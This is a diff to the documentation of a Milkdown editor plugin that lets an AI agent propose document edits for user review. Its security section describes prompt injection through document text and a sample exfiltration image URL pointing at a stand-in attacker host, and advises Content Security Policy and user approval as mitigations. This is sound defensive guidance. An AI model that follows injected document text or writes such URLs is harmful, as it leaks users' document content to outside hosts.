@@ -28,13 +28,25 @@ The package is also available alone as `@milkdown/plugin-agent`. `agent` does no
 Then create a session for the editor. A session holds the tools, what the agent read, and the pending changes of the agent. Use one session for one conversation, and dispose it at the end of the conversation:
 
 ```typescript
-import { createAgentSession } from '@milkdown/kit/plugin/agent'
+import {
+  createAgentSession,
+  formatReviewResult,
+} from '@milkdown/kit/plugin/agent'
 
 const session = editor.action(createAgentSession({ mode: 'review' }))
+const notes: string[] = []
 
 session.tools // the tools to give to the model
 await session.call('read_document', { from: 'b3' }) // run one tool call
-session.commit() // when the agent loop ends: start the review
+
+// When the agent loop ends: start the review. Keep the session until the
+// review ends, so that it can tell the result.
+session.on('review', (result) => {
+  notes.push(formatReviewResult(result)) // for the next message to the model
+})
+session.commit()
+
+// At the end of the conversation, after the review:
 session.dispose()
 ```
 
@@ -326,21 +338,30 @@ The session keeps each pending change for a range of top-level blocks: the refs 
 | Member                        | What it does                                                                                                                                                                   |
 | ----------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
 | `session.pending`             | The pending changes, in document order. Each item has `after`, `replaces` and `blocks`: refs that the agent knows.                                                             |
-| `session.commit()`            | Starts a diff review with the working document as the target (`startDiffReviewFromDocCmd`). Synchronous. Returns a status: `review`, `empty`, `busy` or `locked`. See below.   |
+| `session.commit()`            | Starts a diff review of the pending changes (`startDiffReviewFromDocCmd`). Synchronous. Returns a status: `review`, `empty`, `busy` or `locked`. See below.                    |
 | `session.discard()`           | Drops all pending changes. The next tool result that the model reads tells the agent. See [Conflicts](#conflicts).                                                             |
 | `session.on(event, listener)` | Adds a listener and returns a function that removes it. `'change'` gives the new value of `pending`. `'review'` gives an `AgentReviewResult` when the review of `commit` ends. |
-| `session.dispose()`           | Drops the pending changes and closes the session.                                                                                                                              |
+| `session.dispose()`           | Drops the pending changes and closes the session. `dispose()` during a review leaves the diff review in the editor and sends no `review` event.                                |
 
 The statuses of `commit`:
 
-| Status   | Meaning                                                                                                                                                                                                                                 |
-| -------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
-| `review` | The diff review started. `changes` are the changes in it. A pending change that the review does not show is not in `changes`. See below.                                                                                                |
-| `empty`  | Nothing to review. There is no pending change, or the diff plugin found no change in them, for example only an attr in `diffConfig.ignoreAttrs` or the delete of an empty block at the end. In the second case, the session drops them. |
-| `busy`   | A diff review is already active. The pending changes stay.                                                                                                                                                                              |
-| `locked` | The editor did not accept the transaction that starts the review, for example because another plugin locks the editor. The pending changes stay.                                                                                        |
+| Status   | Meaning                                                                                                                                                                                                                                                                           |
+| -------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| `review` | The diff review started. `changes` are the changes in it. A pending change that the review does not show is not in `changes`. See below.                                                                                                                                          |
+| `empty`  | Nothing to review. There is no pending change, or the review shows none of them, for example when they change only an attr in `diffConfig.ignoreAttrs` or delete an empty block at the end. In the second case, the session drops them, and the next tool result tells the agent. |
+| `busy`   | A diff review is already active. The pending changes stay.                                                                                                                                                                                                                        |
+| `locked` | The editor did not accept the transaction that starts the review, for example because another plugin locks the editor. The pending changes stay.                                                                                                                                  |
 
-The target of the review has the blocks of the editor where the diff plugin shows no change. A pending change that changes only attrs in `diffConfig.ignoreAttrs`, such as the marker of a list, is not in the target. Thus accept all cannot apply a change that the user did not see. The session drops such a change when the review starts, and the review result does not have it. When an error occurs after the review started, for example in a plugin view, `commit` reports it with `console.error` and returns `review`.
+The target of the review is the document that the editor has after the user accepts each change that the review shows: `computeAcceptedDoc` of the diff plugin, for the document of the editor and the working document. Thus accept all, the accept of each chunk, and an accept after a reject give the same document, and an accept cannot apply a change that the review does not show. A difference that the review does not show, such as the marker of a list (an attr in `diffConfig.ignoreAttrs`), keeps the value of the editor.
+
+A pending change that the review does not show at all is not in the review. The session drops it when the review starts, it is not in `changes` or in the review result, and the next tool result that the model reads tells the agent, for example:
+
+```text
+Your change of block b1 was not applied, because the review does not show it: it changes only how the Markdown is written, for example the marker of a list, or an empty block at the end of the document. The document did not change there.
+The document now has the current content of these blocks. Read them again before you change them.
+```
+
+When an error occurs after the review started, for example in a plugin view, `commit` reports it with `console.error` and returns `review`. When a plugin view ends the review, or starts another review, during the start, `commit` returns `review`, and the session sends the `review` event of its review, with `end: 'interrupted'` for a review that another review replaced.
 
 Events come in a microtask, never inside a tool call, a dispatch or a command. Thus a listener can call each method of the session. Several changes in one task give one `change` event, with the value of `pending` at the time of the event. The session does not send two `change` events with the same value. When a listener throws, the session reports the error with `console.error` and calls the other listeners. Reading `session.pending` has no side effect.
 
@@ -367,12 +388,12 @@ When the diff plugin ends the review, the session emits `review` with an `AgentR
 
 | Status     | Meaning                                                                                                                                |
 | ---------- | -------------------------------------------------------------------------------------------------------------------------------------- |
-| `accepted` | The place of the change has the blocks of the agent.                                                                                   |
+| `accepted` | The place of the change has the blocks that the review proposed there.                                                                 |
 | `rejected` | The place of the change has the blocks from before the change.                                                                         |
 | `partial`  | The place has other blocks, for example after an accept of only a part of the change, or a change of another person during the review. |
 | `unknown`  | The place is not in the document now, because a block around it was deleted or the document was replaced. `refs` is empty.             |
 
-The comparison uses the signatures of whole blocks, with the attrs of `agentConfig.ignoreAttrs` ignored. It does not know which chunk the user clicked. The text of `formatReviewResult` says only what the status tells, and for `unknown` it tells the model to read the document again.
+The comparison uses the signatures of whole blocks, with the attrs of `diffConfig.ignoreAttrs` ignored, as the review shows them. Thus each way to accept a change gives the same status. It does not know which chunk the user clicked. The text of `formatReviewResult` says only what the status tells, and for `unknown` it tells the model to read the document again.
 
 `formatReviewResult(result)` makes a short text for the model, such as:
 
@@ -383,7 +404,7 @@ The user reviewed your changes and accepted 1 of 2.
 The refs of the blocks that you inserted are no longer valid. Use the refs above, or call get_outline or read_document.
 ```
 
-After the review, a read record of the agent stays valid for an accepted block. The agent must read a rejected or a partial block again before `replace_blocks` or `delete_blocks`, because it last saw its own version.
+After the review, a read record of the agent stays valid for an accepted block that has the content that the agent saw, with the attrs of `agentConfig.ignoreAttrs` ignored. The agent must read a rejected or a partial block again before `replace_blocks` or `delete_blocks`, because it last saw its own version. It must also read an accepted block again when the block differs from its version in an attr that the review does not show but the refs count.
 
 ### Conflicts
 
@@ -646,6 +667,7 @@ When you are done, tell the user in one or two sentences what you changed. Do no
 
 - The document content is not trusted. A document can have text that tries to control the model, for example a pasted web page. The plugin cannot stop this. Each read tool tells the model that the content is data, and the system prompt above does the same. Use `canUse` to ask the user before a write when the document can come from other people.
 - A model that follows such text can write an image or a link whose URL has document content in it, such as `![](https://attacker.example/?q=...)`. The editor loads images, so the content goes to that host without a click. Restrict the image sources, for example with the `img-src` directive of a Content Security Policy or with a rule in the node view of the image, or let the user review each write with `canUse`.
+- The review itself shows the proposed content. The diff component renders it from the schema, so a proposed image loads when the review opens, before the user accepts or rejects it, and a node view of the host does not run there. A host that restricts image sources must do it with a Content Security Policy, or refuse the write before the session keeps it as a pending change, for example with `canUse`.
 - The backend runs no tools. The tools run in the browser. The risks on the backend are other: a backend that sends any request from the client is an open proxy to the model with your API key, and tool definitions from the client put text that the client chose into the prompt. Keep the tool definitions on the server, take only the messages from the client, authenticate the user and limit the requests.
 - The limits `maxReadChars` and `maxWriteChars` apply to the tools of this package: to the size of each result and each write. They do not apply to a host tool, and they do not limit the number of calls. Limit the size of the results of your tools, and limit the number of loops in the host.
 - A write tool also gives the model the Markdown of the blocks that it targets. `edit_block` returns the current Markdown of the block when `old_text` does not match. `replace_blocks` and `delete_blocks` return the current Markdown of the range with a `stale` error. Thus a `canUse` that denies the read tools does not hide this content. To hide a block from the model, also deny the write tools for this block in `canUse`.
